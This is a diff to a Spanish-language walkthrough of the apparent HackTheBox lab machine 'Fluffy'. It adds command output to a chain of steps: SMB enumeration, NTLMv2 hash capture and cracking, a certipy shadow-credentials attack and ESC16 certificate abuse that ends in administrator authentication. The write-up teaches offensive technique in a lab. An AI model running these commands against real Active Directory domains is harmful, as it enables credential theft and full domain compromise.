@@ -48,7 +48,7 @@ nmap -sCV -Pn -p53,88,139,389,445,464,593,636,3268,3269,5985,9389 -oN services.t
 | 5985/tcp | WinRM | |
 | 9389/tcp | AD Web Services | |
 
-Añadimos el dominio y el DC a `/etc/hosts`. Más adelante, sin esta línea, Certipy fallaba con `No route to host` al intentar resolver `dc01.fluffy.htb`:
+Añadimos el dominio y el DC a `/etc/hosts`. Más adelante, sin esta línea, Certipy fallaba con `socket connection error ... [Errno 113] No route to host` al usar `dc01.fluffy.htb` como objetivo:
 
 ```bash
 echo '<IP_FLUFFY> fluffy.htb dc01.fluffy.htb' | sudo tee -a /etc/hosts
@@ -59,6 +59,10 @@ echo '<IP_FLUFFY> fluffy.htb dc01.fluffy.htb' | sudo tee -a /etc/hosts
 ```bash
 nxc smb <IP_FLUFFY> -u j.fleischman -p '<PASS_JFLEISCHMAN>' --shares
 nxc smb <IP_FLUFFY> -u j.fleischman -p '<PASS_JFLEISCHMAN>' --users
+```
+
+```text
+SMB  <IP_FLUFFY>  445  DC01  [*] Windows 10 / Server 2019 Build 17763 x64 (name:DC01) (domain:fluffy.htb) (signing:True) (SMBv1:None) (Null Auth:True)
 ```
 
 | Share | Permisos |
@@ -76,6 +80,11 @@ Usuarios del dominio (además de los integrados): `ca_svc`, `ldap_svc`, `winrm_s
 ```bash
 smbclient //<IP_FLUFFY>/IT -U 'fluffy.htb/j.fleischman%<PASS_JFLEISCHMAN>'
 smb: \> ls
+  Everything-1.4.1.1026.x64            D        0  ...
+  Everything-1.4.1.1026.x64.zip        A  1827464  ...
+  KeePass-2.58                         D        0  ...
+  KeePass-2.58.zip                     A  3225346  ...
+  Upgrade_Notice.pdf                   A   169963  ...
 smb: \> get Upgrade_Notice.pdf
 ```
 
@@ -138,7 +147,7 @@ Al cabo de unos segundos, un usuario de la máquina "extrae" el ZIP y Responder 
 ```text
 [SMB] NTLMv2-SSP Client   : <IP_FLUFFY>
 [SMB] NTLMv2-SSP Username : FLUFFY\p.agila
-[SMB] NTLMv2-SSP Hash     : p.agila::FLUFFY:1122334455667788:<...>
+[SMB] NTLMv2-SSP Hash     : p.agila::FLUFFY:bd6d6e9349e104aa:<...>
 ```
 
 Un NTLMv2 no sirve para pass-the-hash, pero sí se puede crackear:
@@ -151,7 +160,7 @@ Sale con rockyou: `p.agila:<PASS_PAGILA>`.
 
 ```bash
 nxc smb   <IP_FLUFFY> -u p.agila -p '<PASS_PAGILA>'   # [+]
-nxc winrm <IP_FLUFFY> -u p.agila -p '<PASS_PAGILA>'   # [-] sin WinRM
+nxc winrm <IP_FLUFFY> -u p.agila -p '<PASS_PAGILA>'   # [-] fluffy.htb\p.agila:<PASS_PAGILA>
 ```
 
 Credenciales válidas, pero sin shell. Toca mirar qué puede hacer en el dominio.
@@ -191,11 +200,13 @@ Kerberos exige que el reloj esté sincronizado con el DC, y aquí iba 7 horas po
 ```bash
 sudo timedatectl set-ntp off
 sudo ntpdate <IP_FLUFFY>
+# ... time stepped by 25200.46...
 ```
 
 ```bash
 certipy-ad shadow auto -u p.agila@fluffy.htb -p '<PASS_PAGILA>' -account winrm_svc -dc-ip <IP_FLUFFY> -target dc01.fluffy.htb
-# [*] Adding Key Credential with device ID ... to the Key Credentials for 'winrm_svc'
+# [*] Targeting user 'winrm_svc'
+# [*] Successfully added Key Credential with device ID ... to the Key Credentials for 'winrm_svc'
 # [*] Got TGT
 # [*] Trying to retrieve NT hash for 'winrm_svc'
 # [*] Restoring the old Key Credentials for 'winrm_svc'
@@ -233,10 +244,16 @@ Certificate Authorities
     CA Name                             : fluffy-DC01-CA
     DNS Name                            : DC01.fluffy.htb
     ...
+    Web Enrollment
+      HTTP                              : Enabled: False
+      HTTPS                             : Enabled: False
+    User Specified SAN                  : Disabled
+    Request Disposition                 : Issue
     Disabled Extensions                 : 1.3.6.1.4.1.311.25.2
     ...
     [!] Vulnerabilities
       ESC16                             : Security Extension is disabled.
+Certificate Templates                   : [!] Could not find any certificate templates
 ```
 
 ### Por qué es grave
@@ -261,16 +278,23 @@ certipy-ad account -u p.agila@fluffy.htb -p '<PASS_PAGILA>' -dc-ip <IP_FLUFFY> -
 # [*] Successfully updated 'ca_svc'
 ```
 
-**2. Pedir un certificado como `ca_svc`** con la plantilla `User`. El primer intento se quedó colgado con un timeout de RPC; indicando la IP del objetivo y subiendo el timeout funcionó:
+**2. Pedir un certificado como `ca_svc`** con la plantilla `User`. El primer intento falló:
+
+```text
+[-] Got error: The NETBIOS connection with the remote host timed out.
+```
+
+Indicando la IP del objetivo y subiendo el timeout funcionó:
 
 ```bash
 certipy-ad req -u ca_svc@fluffy.htb -hashes :<NT_HASH_CA_SVC> -dc-ip <IP_FLUFFY> \
   -target dc01.fluffy.htb -target-ip <IP_FLUFFY> -timeout 30 \
   -ca fluffy-DC01-CA -template User
+# [*] Request ID is 21
 # [*] Successfully requested certificate
 # [*] Got certificate with UPN 'administrator'
 # [*] Certificate has no object SID
-# [*] Saving certificate and private key to 'administrator.pfx'
+# [*] Wrote certificate and private key to 'administrator.pfx'
 ```
 
 Las dos líneas clave: el UPN es `administrator` y el certificado **no tiene SID**. Eso es ESC16 en una frase.
@@ -282,12 +306,20 @@ certipy-ad account -u p.agila@fluffy.htb -p '<PASS_PAGILA>' -dc-ip <IP_FLUFFY> -
 ```
 
 > [!warning] La máquina se limpia sola
-> La primera vez este paso falló con un error de permisos: una tarea de limpieza de la máquina había sacado a `p.agila` de `Service Accounts`, y con eso perdía el `GenericWrite` sobre `ca_svc`. Bastó con volver a añadirla con `bloodyAD add groupMember` y repetir el `update`. Si un permiso que funcionaba hace diez minutos deja de funcionar, comprobar los grupos antes de pensar en otra cosa.
+> La primera vez este paso falló:
+>
+> ```text
+> [-] User 'P.AGILA' doesn't have permission to update these attributes on 'ca_svc'
+> ```
+>
+> Una tarea de limpieza de la máquina había sacado a `p.agila` de `Service Accounts`, y con eso perdía el `GenericWrite` sobre `ca_svc`. Como el UPN seguía siendo `administrator`, el `certipy auth` de después falló con `[-] Name mismatch between certificate and user 'administrator'`. Bastó con volver a añadirla con `bloodyAD add groupMember`, repetir el `update` (`Successfully updated 'ca_svc'`) y autenticarse de nuevo. Si un permiso que funcionaba hace diez minutos deja de funcionar, comprobar los grupos antes de pensar en otra cosa.
 
 **4. Autenticarse con el certificado:**
 
 ```bash
 certipy-ad auth -pfx administrator.pfx -username administrator -domain fluffy.htb -dc-ip <IP_FLUFFY>
+# [*] Certificate identities:
+# [*]     SAN UPN: 'administrator'
 # [*] Using principal: 'administrator@fluffy.htb'
 # [*] Got TGT
 # [*] Saving credential cache to 'administrator.ccache'
